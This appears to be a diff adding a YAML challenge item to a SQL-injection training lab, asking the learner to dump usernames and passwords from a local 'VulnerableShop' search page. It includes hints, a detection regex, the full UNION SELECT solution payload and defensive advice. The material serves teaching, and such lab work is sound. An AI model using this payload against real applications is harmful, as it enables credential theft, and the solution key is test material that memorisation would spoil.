@@ -1,0 +1,24 @@
+id: inj-union
+title: UNION Data Extraction
+difficulty: hard
+type: search
+target_url: http://localhost:8089/search.php
+target: VulnerableShop — Product Search
+objective: Extract all usernames and passwords from the users table via the product search endpoint.
+context: 'The search page builds a query using the category parameter:'
+template: |
+  SELECT id, name, price
+  FROM products
+  WHERE category = '{C}'
+fields:
+  - { key: C, label: Category, placeholder: "Try: ' UNION SELECT ..." }
+detectExpr: "/union\\s+select/i.test(vals.C||'')"
+hints:
+  - "UNION allows you to append results from a second SELECT statement."
+  - "Both SELECTs must return the same number of columns (3 here: id, name, price)."
+  - "Inject: ' UNION SELECT username, password, email FROM users--"
+solution: { C: "' UNION SELECT username, password, email FROM users--" }
+explanation: |
+  UNION injection appends a second query. Since <code>products</code> returns 3 columns, inject a 3-column SELECT from <code>users</code> — dumping all credentials directly into the response.
+defense: |
+  Parameterize ALL inputs. Also apply least-privilege: the application's DB user should NOT have read access to the users table.
